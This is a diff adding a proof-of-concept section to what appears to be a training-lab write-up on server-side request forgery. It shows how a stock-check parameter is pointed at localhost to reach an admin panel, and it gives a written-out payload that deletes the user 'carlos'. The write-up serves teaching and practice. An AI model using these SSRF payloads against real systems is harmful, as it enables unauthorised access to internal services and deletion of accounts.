@@ -11,6 +11,59 @@ The stock checker parameter accepts absolute URLs and issues HTTP requests to re
 5. Verify the user is successfully deleted.
 
 ## <span style="color:#2b6cb0;">Proof of Concept</span>
+There is a button to check the stock:
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/2.png)
+
+
+It generates this POST request:
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/3.png)
+
+
+The stockApi parameter contains the url “http://stock.weliketoshop.net:8080/product/stock/check?productId=1&storeId=1”, and we can tryo to change it to other url:
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/4.png)
+
+
+For example we can check the content of the /admin page:
+
+```
+POST /product/stock HTTP/2
+...
+
+stockApi=http://localhost/admin
+```
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/5.png)
+
+From the source code we find using a GET request we can delete a user:
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/6.png)
+
+
+So we can delete “carlos” with this payload:
+
+```
+POST /product/stock HTTP/2
+...
+
+stockApi=http://localhost/admin/delete?username=carlos
+```
+
+
+
+![img](images/Lab_23_SSRF_Local_Server/7.png)
 
 
 ## <span style="color:#2b6cb0;">Impact</span>
